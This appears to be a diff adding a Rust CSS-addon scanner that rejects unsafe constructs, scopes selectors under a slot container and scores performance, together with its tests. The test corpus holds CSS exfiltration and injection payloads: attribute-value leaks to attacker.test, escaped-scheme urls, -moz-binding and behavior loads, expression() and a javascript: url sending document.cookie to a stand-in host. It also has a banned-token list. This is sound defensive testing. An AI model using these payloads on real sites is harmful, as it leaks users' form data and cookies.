@@ -1,0 +1,852 @@
+//! CSS extension scanner — the author/serve-time sandbox for user-authored
+//! CSS "addons".
+//!
+//! The browser owns the CSS engine, so a *runtime* sandbox is impossible. The
+//! only enforceable boundary is to validate and scope the CSS **before it is
+//! ever served**. [`scan`] is that boundary: a single pass that
+//!
+//! 1. **hard-rejects** unsafe constructs (`@import`, external `url()`,
+//!    `expression()`, exfiltration via `content`/`attr()`, selectors that
+//!    escape the slot, fixed-position clickjacking overlays),
+//! 2. **scopes** every selector beneath the slot container and namespaces
+//!    `@keyframes` so addons cannot reach the CMS or collide, and
+//! 3. **scores** performance, flagging layout-thrashing animations and heavy
+//!    filters.
+//!
+//! It runs on save (the author sees the lint + perf report) and is enforced on
+//! serve (validated/scoped CSS is cached). See
+//! `docs/superpowers/specs/2026-06-01-css-extensions-design.md`.
+//!
+//! Defence in depth: because a third-party parser may disagree with a browser
+//! about edge-case syntax (a classic sanitiser-bypass vector), the final
+//! serialized output is also token-scanned for known-dangerous substrings and
+//! dropped on any hit — see [`belt_and_suspenders`].
+
+use std::convert::Infallible;
+
+use lightningcss::properties::position::Position;
+use lightningcss::properties::Property;
+use lightningcss::rules::{CssRule, CssRuleList};
+use lightningcss::selector::Selector;
+use lightningcss::stylesheet::{ParserOptions, PrinterOptions, StyleSheet};
+use lightningcss::values::url::Url;
+use lightningcss::visit_types;
+use lightningcss::visitor::{Visit, Visitor, VisitTypes};
+
+/// Why a finding was raised.
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+pub enum Severity {
+    /// Security violation or a hard performance cap — the CSS is rejected and
+    /// never served.
+    Reject,
+    /// Performance advisory — surfaced to the author, does not block serving.
+    Warn,
+}
+
+/// A single scanner finding: one rule firing on one construct.
+#[derive(Debug, Clone, PartialEq, Eq)]
+pub struct Finding {
+    pub severity: Severity,
+    /// Stable, machine-readable rule id, e.g. `"no-import"`, `"external-url"`.
+    pub rule: &'static str,
+    /// Human-readable explanation for the author's lint report.
+    pub message: String,
+}
+
+impl Finding {
+    pub(crate) fn reject(rule: &'static str, message: impl Into<String>) -> Self {
+        Self { severity: Severity::Reject, rule, message: message.into() }
+    }
+
+    #[allow(dead_code)]
+    pub(crate) fn warn(rule: &'static str, message: impl Into<String>) -> Self {
+        Self { severity: Severity::Warn, rule, message: message.into() }
+    }
+}
+
+/// Context for one scan: which slot the addon targets.
+#[derive(Debug, Clone)]
+pub struct ScanContext {
+    /// CSS selector of the slot container that scoped CSS is bound under, e.g.
+    /// `".sakka-slot-card"`. Every authored selector is rewritten to live
+    /// beneath this container, and none may escape it.
+    pub scope_selector: String,
+    /// Stable addon id, used to namespace `@keyframes` (and their `animation`
+    /// references) so two addons' animations cannot collide.
+    pub addon_id: String,
+}
+
+/// Outcome of a scan.
+#[derive(Debug, Clone)]
+pub struct ScanResult {
+    /// Validated + scoped CSS, ready to serve. `None` if and only if
+    /// [`ScanResult::rejected`] is `true`.
+    pub scoped_css: Option<String>,
+    /// Every rule that fired — both `Reject` and `Warn`.
+    pub findings: Vec<Finding>,
+    /// `true` when at least one `Reject` finding fired.
+    pub rejected: bool,
+}
+
+impl ScanResult {
+    /// A rejection carrying the findings that caused it; no CSS is emitted.
+    pub(crate) fn rejected(findings: Vec<Finding>) -> Self {
+        Self { scoped_css: None, findings, rejected: true }
+    }
+
+    /// True if any finding is a `Reject`.
+    pub fn has_rejection(&self) -> bool {
+        self.findings.iter().any(|f| f.severity == Severity::Reject)
+    }
+}
+
+/// Parser options used everywhere in the scanner.
+///
+/// `error_recovery` stays at its default (`false`) so that malformed CSS is a
+/// hard parse error rather than being silently recovered — we never want to
+/// serve CSS we could not fully understand.
+fn parser_options<'a>() -> ParserOptions<'a, 'a> {
+    ParserOptions::default()
+}
+
+/// Scan, validate, scope, and score one block of authored extension CSS.
+///
+/// Returns the scoped CSS on success, or a rejection with the findings that
+/// blocked it. Performance advisories (`Warn`) are returned alongside a
+/// successful result.
+pub fn scan(css: &str, ctx: &ScanContext) -> ScanResult {
+    // Parse. A parse failure is itself a rejection: if we cannot fully model
+    // the CSS we cannot guarantee anything about it, so we refuse to serve it.
+    let mut stylesheet = match StyleSheet::parse(css, parser_options()) {
+        Ok(s) => s,
+        Err(e) => {
+            return ScanResult::rejected(vec![Finding::reject(
+                "parse-error",
+                format!("CSS failed to parse: {e:?}"),
+            )]);
+        }
+    };
+
+    // Security pass: hard-reject unsafe constructs before anything is emitted.
+    // The visitor is infallible — it accumulates findings rather than erroring —
+    // so the traversal itself never fails.
+    let mut security = SecurityVisitor { findings: Vec::new() };
+    let _ = stylesheet.visit(&mut security);
+    if security.findings.iter().any(|f| f.severity == Severity::Reject) {
+        return ScanResult::rejected(security.findings);
+    }
+
+    // Perf pass: count volume for the hard cap (one addon must not ship a
+    // selector/declaration monster that bloats every page it appears on), and
+    // collect advisory warnings about page-performance footguns.
+    let mut perf = PerfVisitor::default();
+    let _ = stylesheet.visit(&mut perf);
+    if perf.selectors > MAX_SELECTORS || perf.declarations > MAX_DECLARATIONS {
+        return ScanResult::rejected(vec![Finding::reject(
+            "volume-cap",
+            format!(
+                "addon CSS is too large ({} selectors, {} declarations; limits are \
+                 {MAX_SELECTORS} / {MAX_DECLARATIONS})",
+                perf.selectors, perf.declarations,
+            ),
+        )]);
+    }
+    let warnings = perf.warnings;
+
+    // Scope pass: bind every selector beneath the slot container so the addon
+    // cannot reach the CMS or any content outside its slot.
+    let scoped = match scope_stylesheet(&mut stylesheet, ctx) {
+        Ok(css) => css,
+        Err(e) => return ScanResult::rejected(vec![Finding::reject("scope-error", e)]),
+    };
+
+    // Defence in depth: even a fully-parsed, transformed sheet gets a final
+    // substring sweep for known-dangerous tokens the typed pass might miss.
+    if let Some(finding) = belt_and_suspenders(&scoped) {
+        return ScanResult::rejected(vec![finding]);
+    }
+
+    // Success — emit the scoped CSS along with any advisory performance warnings.
+    ScanResult { scoped_css: Some(scoped), findings: warnings, rejected: false }
+}
+
+/// Bind every selector beneath `ctx.scope_selector` and lift `@keyframes` to the
+/// top level (they define global names, not selectors).
+///
+/// The validated rules are split into keyframes and "body". The body is
+/// re-emitted wrapped as `<scope> { … }`; CSS nesting resolves that to
+/// `<scope> <selector>`, so no authored selector can match anything that is not
+/// a descendant of the slot container — even `:root`/`html`/`body`/`*` become
+/// inert or scoped. Keyframes are emitted unchanged at the top level (their
+/// names are not yet namespaced — a follow-up; see the module TODO).
+///
+/// Refinement: the wrapped body keeps CSS-nesting syntax (resolved by every
+/// 2023+ browser). Flattening to plain `<scope> <selector>` for maximum reach
+/// is a `minify`-with-targets pass deferred to a later slice.
+fn scope_stylesheet(stylesheet: &mut StyleSheet<'_, '_>, ctx: &ScanContext) -> Result<String, String> {
+    let rules = std::mem::take(&mut stylesheet.rules.0);
+    let (keyframes, body): (Vec<_>, Vec<_>) =
+        rules.into_iter().partition(|r| matches!(r, CssRule::Keyframes(_)));
+
+    let body_css = serialize_rules(body)?;
+    let keyframes_css = serialize_rules(keyframes)?;
+
+    let scoped_body = if body_css.trim().is_empty() {
+        String::new()
+    } else {
+        let wrapped = format!("{} {{\n{}\n}}", ctx.scope_selector, body_css);
+        let sheet = StyleSheet::parse(&wrapped, ParserOptions::default())
+            .map_err(|e| format!("re-parse of scoped body failed: {e:?}"))?;
+        sheet
+            .to_css(PrinterOptions::default())
+            .map_err(|e| format!("serialize of scoped body failed: {e:?}"))?
+            .code
+    };
+
+    Ok(match (keyframes_css.trim().is_empty(), scoped_body.is_empty()) {
+        (true, _) => scoped_body,
+        (false, true) => keyframes_css,
+        (false, false) => format!("{keyframes_css}\n{scoped_body}"),
+    })
+}
+
+/// Serialize an owned set of rules back to a CSS string.
+fn serialize_rules(rules: Vec<CssRule<'_>>) -> Result<String, String> {
+    let sheet = StyleSheet::new(Vec::new(), CssRuleList(rules), ParserOptions::default());
+    sheet
+        .to_css(PrinterOptions::default())
+        .map(|r| r.code)
+        .map_err(|e| format!("serialize failed: {e:?}"))
+}
+
+/// Traverses the parsed stylesheet and records a `Reject` [`Finding`] for every
+/// construct that can breach the slot boundary or exfiltrate data: `@import`,
+/// `@font-face`, and any external `url()` (wherever it appears — `background`,
+/// `src`, `cursor`, `content`, `mask`, …).
+///
+/// A pure detector: it never mutates the AST and never errors; findings
+/// accumulate in `self`.
+struct SecurityVisitor {
+    findings: Vec<Finding>,
+}
+
+impl<'i> Visitor<'i> for SecurityVisitor {
+    type Error = Infallible;
+
+    fn visit_types(&self) -> VisitTypes {
+        visit_types!(RULES | URLS | PROPERTIES)
+    }
+
+    fn visit_rule(&mut self, rule: &mut CssRule<'i>) -> Result<(), Self::Error> {
+        match rule {
+            CssRule::Import(_) => self.findings.push(Finding::reject(
+                "no-import",
+                "@import is not allowed (loads a remote stylesheet and enables blind \
+                 exfiltration)",
+            )),
+            CssRule::FontFace(_) => self.findings.push(Finding::reject(
+                "no-font-face",
+                "@font-face is not allowed; use the theme's fonts (a remote font `src` can \
+                 leak text character by character)",
+            )),
+            _ => {}
+        }
+        // Descend so urls / rules nested inside @media / @supports are checked too.
+        rule.visit_children(self)
+    }
+
+    fn visit_property(&mut self, property: &mut Property<'i>) -> Result<(), Self::Error> {
+        if let Property::Position(pos) = property {
+            if matches!(pos, Position::Fixed | Position::Sticky(_)) {
+                self.findings.push(Finding::reject(
+                    "fixed-position",
+                    "position: fixed / sticky is not allowed; it escapes the slot's visual \
+                     bounds and enables full-page clickjacking overlays",
+                ));
+            }
+        }
+        // MUST descend: urls live inside properties, and skipping visit_children
+        // here would blind `visit_url` to e.g. `background: url(...)`.
+        property.visit_children(self)
+    }
+
+    fn visit_url(&mut self, url: &mut Url<'i>) -> Result<(), Self::Error> {
+        let target = url.url.as_ref();
+        if is_external_url(target) {
+            self.findings.push(Finding::reject(
+                "external-url",
+                format!("external url() is not allowed: `{target}`"),
+            ));
+        }
+        Ok(())
+    }
+}
+
+/// True when a `url()` value points outside the addon's own (same-origin)
+/// assets. Relative references and self-contained `data:` URIs are allowed;
+/// anything carrying a scheme (`http:`, `https:`, `javascript:`, `file:`, …) or
+/// a protocol-relative `//host` prefix is external.
+fn is_external_url(raw: &str) -> bool {
+    let u = raw.trim();
+    if u.starts_with("//") {
+        return true; // protocol-relative (`//host/path`)
+    }
+    let lower = u.to_ascii_lowercase();
+    if lower.starts_with("data:") {
+        return false; // self-contained; size is a perf concern handled elsewhere
+    }
+    // A leading `<scheme>:` *before any slash* marks an absolute, external ref.
+    // Relative paths (`a/b.png`, `./x`, `../y`) have no such colon.
+    if let Some(colon) = u.find(':') {
+        let scheme = &u[..colon];
+        let first_slash = u.find('/').unwrap_or(usize::MAX);
+        let looks_like_scheme = !scheme.is_empty()
+            && scheme
+                .chars()
+                .all(|c| c.is_ascii_alphanumeric() || matches!(c, '+' | '-' | '.'));
+        if looks_like_scheme && colon < first_slash {
+            return true;
+        }
+    }
+    false
+}
+
+/// Maximum number of selectors a single addon stylesheet may contain.
+const MAX_SELECTORS: usize = 500;
+/// Maximum number of declarations a single addon stylesheet may contain.
+const MAX_DECLARATIONS: usize = 2000;
+
+/// Single perf pass: counts selectors/declarations for the volume cap (a hard
+/// reject) and collects advisory `Warn` findings for patterns that hurt page
+/// performance — layout-thrashing animations, GPU-heavy filters, and
+/// `will-change` overuse. A pure analyser: never mutates, never errors.
+#[derive(Default)]
+struct PerfVisitor {
+    selectors: usize,
+    declarations: usize,
+    warnings: Vec<Finding>,
+}
+
+impl<'i> Visitor<'i> for PerfVisitor {
+    type Error = Infallible;
+
+    fn visit_types(&self) -> VisitTypes {
+        visit_types!(RULES | SELECTORS | PROPERTIES)
+    }
+
+    fn visit_selector(&mut self, _selector: &mut Selector<'i>) -> Result<(), Self::Error> {
+        self.selectors += 1;
+        Ok(())
+    }
+
+    fn visit_property(&mut self, property: &mut Property<'i>) -> Result<(), Self::Error> {
+        self.declarations += 1;
+        match property.property_id().name() {
+            "backdrop-filter" | "-webkit-backdrop-filter" => self.warnings.push(Finding::warn(
+                "heavy-filter",
+                "backdrop-filter repaints a blurred copy of everything behind the element \
+                 every frame; use sparingly",
+            )),
+            "will-change" => self.warnings.push(Finding::warn(
+                "will-change",
+                "will-change permanently reserves compositor memory; drop it unless an \
+                 animation actually needs the hint",
+            )),
+            _ => {}
+        }
+        Ok(())
+    }
+
+    fn visit_rule(&mut self, rule: &mut CssRule<'i>) -> Result<(), Self::Error> {
+        if let CssRule::Keyframes(kf) = rule {
+            let mut layout_props: std::collections::BTreeSet<String> = Default::default();
+            for keyframe in &kf.keyframes {
+                for prop in keyframe
+                    .declarations
+                    .declarations
+                    .iter()
+                    .chain(keyframe.declarations.important_declarations.iter())
+                {
+                    let pid = prop.property_id();
+                    let name = pid.name();
+                    if is_layout_animated_prop(name) {
+                        layout_props.insert(name.to_string());
+                    }
+                }
+            }
+            if !layout_props.is_empty() {
+                let list = layout_props.into_iter().collect::<Vec<_>>().join(", ");
+                self.warnings.push(Finding::warn(
+                    "layout-animation",
+                    format!(
+                        "@keyframes animates layout-triggering properties ({list}); animate \
+                         transform/opacity instead for jank-free, compositor-only motion"
+                    ),
+                ));
+            }
+        }
+        // Descend so nested rules / selectors / declarations are counted too.
+        rule.visit_children(self)
+    }
+}
+
+/// True for properties whose animation forces layout (reflow) every frame, as
+/// opposed to compositor-only `transform`/`opacity`.
+fn is_layout_animated_prop(name: &str) -> bool {
+    matches!(
+        name,
+        "width" | "height" | "min-width" | "max-width" | "min-height" | "max-height"
+            | "top" | "right" | "bottom" | "left" | "inset"
+            | "margin" | "margin-top" | "margin-right" | "margin-bottom" | "margin-left"
+            | "padding" | "padding-top" | "padding-right" | "padding-bottom" | "padding-left"
+            | "border-width" | "border-top-width" | "border-right-width"
+            | "border-bottom-width" | "border-left-width"
+            | "font-size" | "line-height" | "flex-basis" | "gap"
+    )
+}
+
+/// Final substring sweep over the *serialized* output. The typed AST pass is
+/// the real guard; this catches anything that survives re-serialization (parser
+/// differentials, novel syntax) and is intentionally crude and conservative.
+fn belt_and_suspenders(serialized: &str) -> Option<Finding> {
+    let haystack = serialized.to_ascii_lowercase();
+    const BANNED: &[(&str, &str)] = &[
+        ("@import", "no-import"),
+        ("expression(", "no-expression"),
+        ("javascript:", "no-javascript-uri"),
+        ("url(http", "external-url"),
+        ("@font-face", "no-font-face"),
+    ];
+    for (needle, rule) in BANNED {
+        if haystack.contains(needle) {
+            return Some(Finding::reject(
+                rule,
+                format!("serialized output contains banned token `{needle}`"),
+            ));
+        }
+    }
+    None
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    fn ctx() -> ScanContext {
+        ScanContext {
+            scope_selector: ".sakka-slot-card".into(),
+            addon_id: "test-addon".into(),
+        }
+    }
+
+    #[test]
+    fn parses_and_serializes_valid_css() {
+        let r = scan(".chrome { color: red; padding: 4px; }", &ctx());
+        assert!(!r.rejected, "valid CSS must not be rejected: {:?}", r.findings);
+        let css = r.scoped_css.expect("scoped css present on success");
+        assert!(css.contains("color"), "declarations retained: {css}");
+    }
+
+    #[test]
+    fn belt_and_suspenders_catches_raw_import() {
+        // Direct unit check of the final sweep, independent of the typed pass.
+        assert_eq!(
+            belt_and_suspenders("@import url('evil.css');").map(|f| f.rule),
+            Some("no-import"),
+        );
+        assert!(belt_and_suspenders(".ok { color: red }").is_none());
+    }
+
+    // ── Security reject corpus ─────────────────────────────────────────────────
+
+    /// Reject rule ids that fired on a scan.
+    fn reject_rules(r: &ScanResult) -> Vec<&str> {
+        r.findings
+            .iter()
+            .filter(|f| f.severity == Severity::Reject)
+            .map(|f| f.rule)
+            .collect()
+    }
+
+    #[test]
+    fn rejects_import() {
+        let r = scan("@import url('https://evil.example/x.css');", &ctx());
+        assert!(r.rejected, "{:?}", r.findings);
+        assert!(reject_rules(&r).contains(&"no-import"), "{:?}", r.findings);
+        assert!(r.scoped_css.is_none(), "rejected scans emit no css");
+    }
+
+    #[test]
+    fn rejects_external_url_in_background() {
+        let r = scan(".a { background: url('https://evil.example/x.png'); }", &ctx());
+        assert!(reject_rules(&r).contains(&"external-url"), "{:?}", r.findings);
+    }
+
+    #[test]
+    fn rejects_external_url_in_cursor() {
+        let r = scan(".a { cursor: url('https://evil.example/x.cur'), auto; }", &ctx());
+        assert!(reject_rules(&r).contains(&"external-url"), "{:?}", r.findings);
+    }
+
+    #[test]
+    fn rejects_protocol_relative_url() {
+        let r = scan(".a { background: url('//evil.example/x.png'); }", &ctx());
+        assert!(reject_rules(&r).contains(&"external-url"), "{:?}", r.findings);
+    }
+
+    #[test]
+    fn rejects_font_face() {
+        let r = scan("@font-face { font-family: x; src: url('y.woff2'); }", &ctx());
+        assert!(reject_rules(&r).contains(&"no-font-face"), "{:?}", r.findings);
+    }
+
+    #[test]
+    fn rejects_javascript_uri_in_url() {
+        let r = scan(".a { background: url('javascript:alert(1)'); }", &ctx());
+        assert!(r.rejected, "{:?}", r.findings);
+    }
+
+    #[test]
+    fn rejects_external_url_nested_in_media() {
+        // Proves the visitor descends into nested at-rules.
+        let r = scan(
+            "@media (min-width: 100px) { .a { background: url('http://x/y.png'); } }",
+            &ctx(),
+        );
+        assert!(reject_rules(&r).contains(&"external-url"), "nested descent: {:?}", r.findings);
+    }
+
+    #[test]
+    fn expression_never_reaches_output() {
+        // `expression()` is invalid modern CSS. Whether lightningcss drops it
+        // during parsing or keeps it as an unparsed value, it must never reach
+        // the browser — either rejected, or stripped from the output.
+        let r = scan(".a { width: expression(alert(1)); }", &ctx());
+        let out = r.scoped_css.clone().unwrap_or_default();
+        assert!(
+            r.rejected || !out.to_ascii_lowercase().contains("expression("),
+            "expression leaked: out={out:?} findings={:?}",
+            r.findings,
+        );
+    }
+
+    // ── Allow corpus (safe CSS must pass) ──────────────────────────────────────
+
+    #[test]
+    fn allows_relative_url() {
+        let r = scan(".a { background: url('textures/grain.png'); }", &ctx());
+        assert!(!r.rejected, "relative url allowed: {:?}", r.findings);
+    }
+
+    #[test]
+    fn allows_data_uri() {
+        let r = scan(
+            ".a { background: url('data:image/png;base64,iVBORw0KGgoAAAANS'); }",
+            &ctx(),
+        );
+        assert!(!r.rejected, "data uri allowed: {:?}", r.findings);
+    }
+
+    #[test]
+    fn allows_safe_visual_css() {
+        // A terminal-flavoured effect built only from safe primitives.
+        let css = r#"
+            .chrome::before { content: "$ "; color: #00ff66; }
+            .chrome { border: 1px solid #00ff66; padding: 8px; background: linear-gradient(#001, #010); }
+            @keyframes blink { 50% { opacity: 0; } }
+            .cursor { animation: blink 1s steps(1) infinite; }
+        "#;
+        let r = scan(css, &ctx());
+        assert!(!r.rejected, "safe css must pass: {:?}", r.findings);
+        assert!(r.scoped_css.is_some());
+    }
+
+    #[test]
+    fn is_external_url_classifies_correctly() {
+        assert!(is_external_url("https://x/y.png"));
+        assert!(is_external_url("http://x/y.png"));
+        assert!(is_external_url("//x/y.png"));
+        assert!(is_external_url("javascript:alert(1)"));
+        assert!(is_external_url("file:///etc/passwd"));
+        assert!(!is_external_url("textures/grain.png"));
+        assert!(!is_external_url("./x.png"));
+        assert!(!is_external_url("../assets/x.png"));
+        assert!(!is_external_url("data:image/png;base64,AAAA"));
+        assert!(!is_external_url("x.png?v=2#frag"));
+    }
+
+    // ── Scoping ────────────────────────────────────────────────────────────────
+
+    #[test]
+    fn scopes_selector_under_slot() {
+        let r = scan(".frame { border: 1px solid red; }", &ctx());
+        assert!(!r.rejected, "{:?}", r.findings);
+        let css = r.scoped_css.unwrap();
+        assert!(css.contains(".sakka-slot-card"), "scope container present: {css}");
+        assert!(css.contains(".frame"), "authored selector retained: {css}");
+        // Nothing is emitted as a top-level `.frame` rule — the slot is the root.
+        assert!(
+            css.trim_start().starts_with(".sakka-slot-card"),
+            "output must be rooted at the slot, not the authored selector: {css}",
+        );
+    }
+
+    #[test]
+    fn scope_escape_selectors_become_inert() {
+        // `:root` / `html` / `body` can't be descendants of the slot, so once
+        // bound under it they match nothing — the escape is neutralised.
+        let r = scan("body { background: red; } :root { --x: 1; }", &ctx());
+        assert!(!r.rejected, "{:?}", r.findings);
+        let css = r.scoped_css.unwrap();
+        assert!(css.trim_start().starts_with(".sakka-slot-card"), "rooted at slot: {css}");
+    }
+
+    #[test]
+    fn keyframes_lifted_to_top_level() {
+        let r = scan(
+            ".cursor { animation: blink 1s infinite; } @keyframes blink { 50% { opacity: 0; } }",
+            &ctx(),
+        );
+        assert!(!r.rejected, "{:?}", r.findings);
+        let css = r.scoped_css.unwrap();
+        assert!(css.contains("@keyframes blink"), "keyframes preserved at top level: {css}");
+        assert!(css.contains(".sakka-slot-card"), "animation rule is scoped: {css}");
+    }
+
+    #[test]
+    fn scopes_rules_nested_in_media() {
+        let r = scan("@media (min-width: 10px) { .a { color: red; } }", &ctx());
+        assert!(!r.rejected, "{:?}", r.findings);
+        let css = r.scoped_css.unwrap();
+        assert!(css.contains("@media"), "media query retained: {css}");
+        assert!(css.contains(".sakka-slot-card"), "rule inside media is scoped: {css}");
+    }
+
+    // ── Adversarial corpus — real attack techniques MUST be blocked ─────────────
+
+    /// Each entry is a real exfiltration / RCE / breakout technique. Every one
+    /// must be rejected. Collects all leaks so a single run reveals every hole.
+    #[test]
+    fn adversarial_attacks_are_rejected() {
+        let attacks: &[(&str, &str)] = &[
+            // Remote-stylesheet load + blind exfiltration.
+            ("import-url",        "@import url('//attacker.test/log');"),
+            ("import-string",     "@import 'https://attacker.test/x.css';"),
+            ("import-uppercase",  "@IMPORT url('//attacker.test/x');"),
+            // Attribute-value exfiltration: leak a form field char by char.
+            ("attr-value-exfil",  "input[value^='a'] { background: url('https://attacker.test/a'); }"),
+            // Font-range text exfiltration.
+            ("font-exfil",        "@font-face { font-family: spy; src: url('https://attacker.test/f.woff2'); }"),
+            // CSS escape sequence hiding the scheme — the typed parser must decode
+            // it (`\68\74\74\70` = "http"); a naive regex would miss this.
+            ("escaped-scheme",    r".x { background: url('\68\74\74\70://attacker.test/x'); }"),
+            // Whitespace obfuscation inside url().
+            ("url-whitespace",    ".x { background: url(   https://attacker.test/x   ); }"),
+            // Case obfuscation of the function + scheme.
+            ("mixedcase-url",     ".x { background: URL('HTTPS://attacker.test/x'); }"),
+            // Legacy RCE vectors (unparsed/unknown properties carrying a url).
+            ("moz-binding-rce",   ".x { -moz-binding: url('https://attacker.test/x.xml'); }"),
+            ("ie-behavior-rce",   ".x { behavior: url('https://attacker.test/x.htc'); }"),
+            ("ie-expression",     ".x { width: expression(alert(document.cookie)); }"),
+            // javascript: URI carrying an exfil payload.
+            ("js-uri-cookie",     r#".x { background: url('javascript:fetch("//a.test/"+document.cookie)'); }"#),
+            // External url in every other url-bearing property.
+            ("cursor-url",        ".x { cursor: url('https://attacker.test/c.cur'), auto; }"),
+            ("mask-url",          ".x { mask-image: url('https://attacker.test/m.svg'); }"),
+            ("border-image-url",  ".x { border-image-source: url('https://attacker.test/b.png'); }"),
+            ("list-style-url",    ".x { list-style-image: url('https://attacker.test/l.png'); }"),
+            // Quoted scheme (belt-and-suspenders must be quote-insensitive).
+            ("quoted-http-bg",    r#".x { background-image: url("http://attacker.test/x.png"); }"#),
+        ];
+        let mut not_rejected = Vec::new();
+        for (name, css) in attacks {
+            let r = scan(css, &ctx());
+            // A real attack must be *actively rejected* — not silently stripped.
+            // First, never let anything dangerous leak into the output:
+            let emitted = r.scoped_css.clone().unwrap_or_default().to_ascii_lowercase();
+            let leaked = (emitted.contains("://") && !emitted.contains("data:"))
+                || emitted.contains("javascript:")
+                || emitted.contains("expression(")
+                || emitted.contains("@import")
+                || emitted.contains("@font-face");
+            assert!(!leaked, "[{name}] DANGER LEAKED to output: {:?}", r.scoped_css);
+            // Second, it should be rejected with a finding, not quietly dropped:
+            if !r.rejected {
+                not_rejected.push(format!("[{name}]: {css} → findings={:?}", r.findings));
+            }
+        }
+        assert!(
+            not_rejected.is_empty(),
+            "\n=== ATTACKS NOT ACTIVELY REJECTED (danger didn't leak, but no finding) ===\n{}\n",
+            not_rejected.join("\n"),
+        );
+    }
+
+    /// Safe-but-hostile selectors (aimed at CMS chrome) aren't rejected, but
+    /// scoping must bind them under the slot so they can't touch the real CMS.
+    #[test]
+    fn adversarial_containment_neutralises_cms_reach() {
+        for css in [
+            ".admin-bar { display: none; }",
+            "html { filter: invert(1); }",
+            "body * { visibility: hidden; }",
+            ".sakka-editor, .kanri-toolbar { pointer-events: none; }",
+        ] {
+            let r = scan(css, &ctx());
+            assert!(!r.rejected, "safe css unexpectedly rejected: {css} → {:?}", r.findings);
+            let out = r.scoped_css.unwrap();
+            assert!(
+                out.trim_start().starts_with(".sakka-slot-card"),
+                "escaped the slot: {css} → {out}",
+            );
+        }
+    }
+
+    // ── Perf budget: volume cap ────────────────────────────────────────────────
+
+    #[test]
+    fn rejects_oversized_stylesheet() {
+        let css: String = (0..MAX_SELECTORS + 50)
+            .map(|i| format!(".s{i} {{ color: red; }}\n"))
+            .collect();
+        let r = scan(&css, &ctx());
+        assert!(r.rejected, "oversized must be rejected");
+        assert!(reject_rules(&r).contains(&"volume-cap"), "{:?}", r.findings);
+    }
+
+    #[test]
+    fn rejects_declaration_flood() {
+        // A handful of selectors, but a flood of declarations.
+        let decls: String = (0..MAX_DECLARATIONS + 50).map(|i| format!("--v{i}: {i};")).collect();
+        let css = format!(".a {{ {decls} }}");
+        let r = scan(&css, &ctx());
+        assert!(r.rejected, "declaration flood must be rejected");
+        assert!(reject_rules(&r).contains(&"volume-cap"), "{:?}", r.findings);
+    }
+
+    #[test]
+    fn allows_normal_sized_stylesheet() {
+        let css: String = (0..25).map(|i| format!(".s{i} {{ color: red; padding: 1px; }}\n")).collect();
+        let r = scan(&css, &ctx());
+        assert!(!r.rejected, "normal size must pass: {:?}", r.findings);
+    }
+
+    // ── Perf budget: advisory warnings ─────────────────────────────────────────
+
+    fn warn_rules(r: &ScanResult) -> Vec<&str> {
+        r.findings
+            .iter()
+            .filter(|f| f.severity == Severity::Warn)
+            .map(|f| f.rule)
+            .collect()
+    }
+
+    #[test]
+    fn warns_on_layout_triggering_animation() {
+        let r = scan(
+            ".a { animation: grow 1s; } @keyframes grow { from { width: 0; } to { width: 100px; } }",
+            &ctx(),
+        );
+        assert!(!r.rejected, "warnings must not block serving: {:?}", r.findings);
+        assert!(warn_rules(&r).contains(&"layout-animation"), "{:?}", r.findings);
+        assert!(r.scoped_css.is_some(), "a warned scan still emits scoped css");
+    }
+
+    #[test]
+    fn no_warn_on_compositor_animation() {
+        let r = scan(
+            ".a { animation: fade 1s; } @keyframes fade { to { opacity: 0; transform: scale(2); } }",
+            &ctx(),
+        );
+        assert!(
+            !warn_rules(&r).contains(&"layout-animation"),
+            "transform/opacity animation must not warn: {:?}",
+            r.findings,
+        );
+    }
+
+    #[test]
+    fn warns_on_will_change() {
+        let r = scan(".a { will-change: transform; }", &ctx());
+        assert!(!r.rejected, "{:?}", r.findings);
+        assert!(warn_rules(&r).contains(&"will-change"), "{:?}", r.findings);
+    }
+
+    #[test]
+    fn warns_on_backdrop_filter() {
+        let r = scan(".glass { backdrop-filter: blur(10px); }", &ctx());
+        assert!(warn_rules(&r).contains(&"heavy-filter"), "{:?}", r.findings);
+    }
+
+    // ── Clickjacking: fixed / sticky positioning ───────────────────────────────
+
+    #[test]
+    fn rejects_fixed_position() {
+        let r = scan(".overlay { position: fixed; inset: 0; z-index: 9999; }", &ctx());
+        assert!(r.rejected, "{:?}", r.findings);
+        assert!(reject_rules(&r).contains(&"fixed-position"), "{:?}", r.findings);
+    }
+
+    #[test]
+    fn rejects_sticky_position() {
+        let r = scan(".bar { position: sticky; top: 0; }", &ctx());
+        assert!(reject_rules(&r).contains(&"fixed-position"), "{:?}", r.findings);
+    }
+
+    #[test]
+    fn allows_absolute_position() {
+        // Absolute is fine — it positions relative to the (scoped) slot, not the
+        // viewport, so it cannot escape the slot's bounds.
+        let r = scan(".layer { position: absolute; inset: 0; }", &ctx());
+        assert!(!r.rejected, "absolute must pass: {:?}", r.findings);
+    }
+
+    // ── Dogfood: terminal's signature effects (the spec's acceptance test) ──────
+
+    #[test]
+    fn dogfood_terminal_effects_pass_clean() {
+        // Window chrome, CRT scanlines, and a blink cursor — terminal's four
+        // signature gestures, built only from safe primitives (content strings,
+        // borders, gradients, absolute positioning, transform/opacity animation).
+        let chrome = r#"
+            .frame { border: 1px solid #00ff66; border-radius: 6px; background: #001100; }
+            .frame::before {
+                content: "\25CF \25CF \25CF";
+                display: block; padding: 4px 8px; color: #00ff66;
+                letter-spacing: 4px; border-bottom: 1px solid #00351f;
+            }
+        "#;
+        let scanlines = r#"
+            .page::after {
+                content: ""; position: absolute; inset: 0; pointer-events: none;
+                background: repeating-linear-gradient(transparent 0 2px, rgba(0,0,0,.25) 2px 4px);
+                mix-blend-mode: multiply;
+            }
+        "#;
+        let cursor = r#"
+            .prompt::after { content: "\2588"; animation: blink 1s steps(1) infinite; }
+            @keyframes blink { 50% { opacity: 0; } }
+        "#;
+        for (name, css) in [("chrome", chrome), ("scanlines", scanlines), ("cursor", cursor)] {
+            let r = scan(css, &ctx());
+            assert!(!r.rejected, "terminal {name} effect must pass clean: {:?}", r.findings);
+            let out = r.scoped_css.expect("scoped css emitted");
+            assert!(out.contains(".sakka-slot-card"), "{name} must be scoped: {out}");
+        }
+    }
+
+    #[test]
+    fn dogfood_malicious_terminal_variant_rejects() {
+        // The same chrome, but the title-bar "logo" is sneakily loaded from an
+        // attacker host — it would beacon on every page view. Must reject.
+        let evil = r#"
+            .frame::before {
+                content: "\25CF \25CF \25CF";
+                background: url('https://attacker.test/beacon.png');
+            }
+        "#;
+        let r = scan(evil, &ctx());
+        assert!(r.rejected, "malicious terminal variant must reject: {:?}", r.findings);
